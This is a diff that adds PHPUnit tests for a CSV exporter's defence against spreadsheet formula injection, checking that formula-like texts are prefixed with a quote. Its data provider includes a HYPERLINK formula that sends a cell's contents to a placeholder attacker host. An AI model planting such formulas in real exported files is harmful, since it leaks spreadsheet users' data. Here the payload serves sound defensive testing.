@@ -341,4 +341,82 @@ final class csv_exporter_test extends \advanced_testcase {
         $this->assertStringContainsString('ñandú über', $output);
         $this->assertTrue(mb_check_encoding($output, 'UTF-8'));
     }
+
+    /**
+     * Texts that a spreadsheet would evaluate as a formula.
+     *
+     * Covers every formula prefix, alone and after a leading space, and a
+     * negative looking name, which is neutralised as well on purpose.
+     *
+     * @return array<string, array{0: string}>
+     */
+    public static function formula_text_provider(): array {
+        return [
+            'equals' => ['=HYPERLINK("http://attacker.invalid/?d="&B2,"x")'],
+            'plus' => ['+SUM(1+1)'],
+            'minus' => ['-2+3'],
+            'at' => ['@SUM(A1:A2)'],
+            'tab' => ["\t=1+1"],
+            'carriage return' => ["\r=1+1"],
+            'space equals' => [' =1+1'],
+            'space plus' => [' +1+1'],
+            'space minus' => [' -1+1'],
+            'space at' => [' @SUM(A1)'],
+            'space tab' => [" \t=1+1"],
+            'space carriage return' => [" \r=1+1"],
+            'negative looking name' => ['-5 points'],
+        ];
+    }
+
+    /**
+     * REPORT-LIFESTORY-SEC-001: formula texts in the course, section, activity
+     * and feedback columns get a leading single quote on every row type.
+     *
+     * @dataProvider formula_text_provider
+     * @param string $text Text that starts like a formula.
+     */
+    public function test_build_csv_neutralises_formula_texts(string $text): void {
+        $payload = self::create_payload();
+        $payload['courses'][0]['name'] = $text;
+        $payload['courses'][0]['sections'][0]['name'] = $text;
+        $payload['courses'][0]['sections'][0]['tasks'] = [self::task($text, $text)];
+        $payload['courses'][0]['sections'][0]['total'] = self::task($text, $text);
+        $payload['courses'][0]['total'] = self::task($text, $text);
+
+        $rows = self::parse_csv(csv_exporter::build_csv($payload));
+
+        $this->assertCount(4, $rows);
+        $expected = "'" . $text;
+        foreach ([1, 2] as $index) {
+            $this->assertSame([$expected, $expected, $expected], array_slice($rows[$index], 0, 3));
+            $this->assertSame($expected, $rows[$index][5]);
+        }
+        $this->assertSame($expected, $rows[3][0]);
+        $this->assertSame('', $rows[3][1]);
+        $this->assertSame($expected, $rows[3][2]);
+        $this->assertSame($expected, $rows[3][5]);
+    }
+
+    /**
+     * REPORT-LIFESTORY-SEC-001: normal texts, the dash placeholder and numeric
+     * columns are written exactly as before the neutralisation.
+     */
+    public function test_build_csv_keeps_normal_texts_and_numeric_columns(): void {
+        $payload = self::create_payload();
+        $task = self::task('Essay 1 - final', 'Good work - keep going = success');
+        $task['range'] = '-5.00-10.00';
+        $ungraded = self::task('Quiz @ home', '');
+        $ungraded['percentage'] = null;
+        $ungraded['range'] = null;
+        $payload['courses'][0]['sections'][0]['tasks'] = [$task, $ungraded];
+
+        $rows = self::parse_csv(csv_exporter::build_csv($payload));
+
+        $this->assertSame(
+            ['Evaluación de diseño ñandú über', 'Leçon d\'œuvre à côté', 'Essay 1 - final', '85', '-5.00-10.00',
+                'Good work - keep going = success'],
+            $rows[1]
+        );
+        $this->assertSame(['Quiz @ home', '-', '-', ''], array_slice($rows[2], 2));
+    }
 }
